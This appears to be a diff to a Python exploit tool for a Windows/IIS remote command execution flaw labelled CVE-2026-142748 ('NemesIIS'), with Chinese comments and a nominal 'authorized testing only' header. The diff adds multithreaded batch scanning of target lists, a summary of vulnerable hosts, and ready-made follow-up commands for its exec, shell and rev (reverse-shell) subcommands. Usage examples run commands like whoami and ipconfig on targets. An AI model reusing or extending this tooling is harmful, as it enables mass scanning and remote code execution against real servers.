@@ -15,6 +15,8 @@ CVE-2026-142748 (NemesIIS) 一体化工具 —— 仅限授权测试
   * --carrier 指定单条载体（编号 #4 / 目录名片段 / 全名都行），后续执行命令不用再枚举 51 条
     --skip-check 与 --carrier 配合，连那 1 条探测请求也省掉
   * 子命令：paths / check / exec / shell / rev / selfcheck
+  * check 支持 -l 批量：-l targets.txt 一行一个目标，多线程扫，末尾汇总命中清单
+    （命中清单里直接给 --carrier 全名，可拿去 exec/shell/rev 复用）
   * exec 两种模式，**默认两步回显（写 %TEMP% 临时文件后读回）**：
       - 默认（无需任何开关）：exec_echo_file，落一个 %TEMP%\nmsXXXXXX.txt 再短请求读回
       - --blind：单请求盲打，不落文件、不回显，只用于 Temp 不可写或不在乎输出的场景
@@ -22,6 +24,8 @@ CVE-2026-142748 (NemesIIS) 一体化工具 —— 仅限授权测试
 
 用法示例：
   python nemesiis_all.py check  -t http://10.0.0.5
+  python nemesiis_all.py check  -l targets.txt --workers 20
+  python nemesiis_all.py check  -l targets.txt --carrier 4 --first-hit
   python nemesiis_all.py check  -t https://10.0.0.5:8443 -p http://127.0.0.1:8080
   python nemesiis_all.py exec   -t http://10.0.0.5 -c "whoami"          # 默认两步回显
   python nemesiis_all.py exec   -t http://10.0.0.5 -c "whoami" --blind  # 盲打，不落文件、无回显
@@ -59,6 +63,7 @@ import string
 import sys
 import threading
 import time
+from concurrent.futures import ThreadPoolExecutor, as_completed
 from urllib.parse import urlsplit, quote
 
 # ---------------------------------------------------------------------------
@@ -442,28 +447,34 @@ class Client:
         return status, headers, body
 
     # -- 载体枚举 ----------------------------------------------------------
-    def resolve(self, carriers, carriers_given=False):
-        """逐条试载体，命中即锁定。返回 bool。"""
+    def resolve(self, carriers, quiet=False):
+        """逐条试载体，命中即锁定。返回 bool。
+
+        quiet=True 用于批量模式：不打印“枚举载体 / 命中”这类逐目标的过程行，
+        由调用方统一汇总，避免几十个目标把屏幕刷乱。
+        """
         if self.carrier:
             return True
         n = len(carriers)
-        eprint("[*] 枚举载体（%d 条）... " % n)
+        if not quiet:
+            eprint("[*] 枚举载体（%d 条）... " % n)
         for i, c in enumerate(carriers, 1):
             path = build_path(vb_marker(), c)
             try:
                 status, headers, _b = self.send(path)
             except Exception as e:
-                if self.verbose:
+                if self.verbose and not quiet:
                     eprint("    [%d/%d] %s -> 连接异常 %r" % (i, n, c[:44], e))
                 continue
             if status == 200 and headers.get("x-marker") == MARKER:
                 self.carrier = c
                 self.carrier_idx = (i, n)
-                eprint("[+] 载体: %s (%d/%d)" % (c, i, n))
-                if n > 1:   # 已经是单条指定时不必再提示复用
-                    eprint("    下次可直接复用：--carrier %d --skip-check" % i)
+                if not quiet:
+                    eprint("[+] 载体: %s (%d/%d)" % (c, i, n))
+                    if n > 1:   # 已经是单条指定时不必再提示复用
+                        eprint("    下次可直接复用：--carrier %d --skip-check" % i)
                 return True
-            if self.verbose:
+            if self.verbose and not quiet:
                 eprint("    [%d/%d] %s -> %s" % (i, n, c[:44], status))
         return False
 
@@ -700,15 +711,47 @@ def burp_packet(client, path_qs):
             "Accept: */*\nConnection: close\n" % (path_qs, client.host_header))
 
 
-def make_client(a):
-    proxy = None
-    if a.proxy:
-        px = urlsplit(a.proxy if "://" in a.proxy else "http://" + a.proxy)
-        if not px.hostname:
-            raise SystemExit("[-] 代理格式不对: %s" % a.proxy)
-        proxy = (px.hostname, px.port or 8080)
-    return Client(a.target, proxy=proxy, timeout=a.timeout,
+def _proxy_of(a):
+    if not a.proxy:
+        return None
+    px = urlsplit(a.proxy if "://" in a.proxy else "http://" + a.proxy)
+    if not px.hostname:
+        raise SystemExit("[-] 代理格式不对: %s" % a.proxy)
+    return (px.hostname, px.port or 8080)
+
+
+def make_client(a, target=None):
+    return Client(target or a.target, proxy=_proxy_of(a), timeout=a.timeout,
                   verify=a.verify, verbose=a.verbose)
+
+
+def load_targets(path):
+    """读目标列表：一行一个，# 开头是注释，空行忽略。
+
+    每行可写 http(s)://host:port、host:port、纯 IP/host；
+    没有 scheme 的自动补 http://。含逗号时只取第一列（兼容导出的 csv）。
+    去重按去掉末尾 / 的小写形式。
+    """
+    if not os.path.isfile(path):
+        raise SystemExit("[-] 目标文件不存在: %s" % path)
+    out, seen = [], set()
+    with io.open(path, encoding="utf-8-sig", errors="replace") as fh:
+        for raw in fh:
+            ln = raw.strip()
+            if not ln or ln.startswith("#"):
+                continue
+            if "," in ln:
+                ln = ln.split(",", 1)[0].strip().strip('"').strip()
+                if not ln:
+                    continue
+            if "://" not in ln:
+                ln = "http://" + ln
+            key = ln.lower().rstrip("/")
+            if key in seen:
+                continue
+            seen.add(key)
+            out.append(ln)
+    return out
 
 
 def _carriers(a):
@@ -776,7 +819,95 @@ def cmd_paths(a):
     return 0
 
 
+def _check_batch(a):
+    """批量检测：从 -l 文件读目标，多线程跑，最后汇总命中清单。"""
+    rows = load_targets(a.list)
+    if a.limit:
+        rows = rows[:a.limit]
+    if not rows:
+        raise SystemExit("[-] 目标列表为空: %s" % a.list)
+
+    cs = _carriers(a)
+    _proxy_of(a)          # 代理写错时在建线程前就报错，别灌成一堆“目标格式不对”
+    workers = max(1, min(a.workers, len(rows)))
+    print("[*] 目标 %d 个；每个目标试 %d 条载体；并发 %d；超时 %ds"
+          % (len(rows), len(cs), workers, a.timeout))
+    if len(cs) == 1:
+        print("[*] 已用 --carrier 指定单条载体：每个目标只发 1 个请求")
+    if a.first_hit:
+        print("[*] --first-hit：命中第一个后立即停止其余目标")
+    if a.packet:
+        eprint("[!] 批量模式不打印 Burp 请求包（用 -t 单目标时才输出）")
+
+    lock = threading.Lock()
+    stop = threading.Event()
+    stat = {"hit": 0, "miss": 0, "err": 0}
+    hits = []
+    t0 = time.time()
+
+    def work(tgt):
+        if stop.is_set():
+            return None
+        try:
+            t = make_client(a, tgt)
+        except ValueError:
+            with lock:
+                stat["err"] += 1
+                print("[-] %-46s 目标格式不对" % tgt, flush=True)
+            return None
+        try:
+            ok = t.resolve(cs, quiet=True)
+        except (socket.timeout, ConnectionError, ssl.SSLError, OSError):
+            ok = False
+        with lock:
+            if ok:
+                stat["hit"] += 1
+                hits.append((tgt, t.carrier, t.carrier_idx))
+                print("[+] %-46s %s" % (tgt, _carrier_desc(t)), flush=True)
+                if a.first_hit:
+                    stop.set()
+            else:
+                stat["miss"] += 1
+                print("[-] %-46s 未命中" % tgt, flush=True)
+        return None
+
+    ex = ThreadPoolExecutor(max_workers=workers)
+    try:
+        futs = [ex.submit(work, u) for u in rows]
+        for fu in as_completed(futs):
+            try:
+                fu.result()
+            except Exception as e:
+                with lock:
+                    stat["err"] += 1
+                eprint("[!] 任务异常: %r" % e)
+    except KeyboardInterrupt:
+        stop.set()
+        eprint("\n[!] 中断，已停止派发")
+    finally:
+        ex.shutdown(wait=False, cancel_futures=True)
+
+    cost = time.time() - t0
+    total = stat["hit"] + stat["miss"] + stat["err"]
+    print("\n[*] 完成 %d/%d：命中 %d  未命中 %d  异常 %d  用时 %.1fs"
+          % (total, len(rows), stat["hit"], stat["miss"], stat["err"], cost))
+    if hits:
+        print("[+] 命中清单（可直接拿去 exec/shell/rev 复用）：")
+        for tgt, c, (i, n) in hits:
+            print("    %-46s --carrier %s" % (tgt, c))
+        print("[*] 后续单打示例：")
+        tgt, carr, _idx = hits[0]
+        print("    python %s exec -t %s --carrier %s --skip-check -c whoami"
+              % (os.path.basename(sys.argv[0]), tgt, carr))
+        return 0
+    return 2
+
+
 def cmd_check(a):
+    if getattr(a, "list", None):
+        return _check_batch(a)
+    if not a.target:
+        raise SystemExit("[-] 用 -t 指定单个目标，或用 -l 指定目标文件（一行一个）")
     t = make_client(a)
     cs = _carriers(a)
     print("[*] 目标 %s   代理 %s" % (t.url, ("%s:%d" % t.proxy) if t.proxy else "直连"))
@@ -970,6 +1101,7 @@ def main():
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="示例:\n"
                "  %(prog)s check  -t http://10.0.0.5\n"
+               "  %(prog)s check  -l targets.txt --workers 20 --first-hit\n"
                "  %(prog)s check  -t https://10.0.0.5:8443 -p http://127.0.0.1:8080\n"
                "  %(prog)s exec   -t http://10.0.0.5 -c \"whoami & hostname\"\n"
                "  %(prog)s exec   -t http://10.0.0.5 -c \"ipconfig\" --blind\n"
@@ -1002,8 +1134,18 @@ def main():
     p = sub.add_parser("paths", help="列出载体路径")
     p.set_defaults(func=cmd_paths)
 
-    p = sub.add_parser("check", help="只检测是否存在漏洞")
-    net(p)
+    p = sub.add_parser("check", help="只检测是否存在漏洞（支持 -l 批量）")
+    net(p, need_target=False)
+    p.add_argument("-t", "--target", default=None,
+                   help="单个目标，如 http://10.0.0.5 或 https://h:8443（与 -l 二选一）")
+    p.add_argument("-l", "--list", default=None, metavar="FILE",
+                   help="目标文件，一行一个（# 注释、空行忽略；无 scheme 自动补 http://）")
+    p.add_argument("--workers", type=int, default=10, metavar="N",
+                   help="批量模式并发数（默认 10）")
+    p.add_argument("--limit", type=int, default=0, metavar="N",
+                   help="批量模式只跑文件里前 N 个目标")
+    p.add_argument("--first-hit", action="store_true",
+                   help="批量模式命中第一个后停止其余目标")
     p.add_argument("--packet", action="store_true", help="命中后打印 Burp 请求包")
     p.set_defaults(func=cmd_check)
 
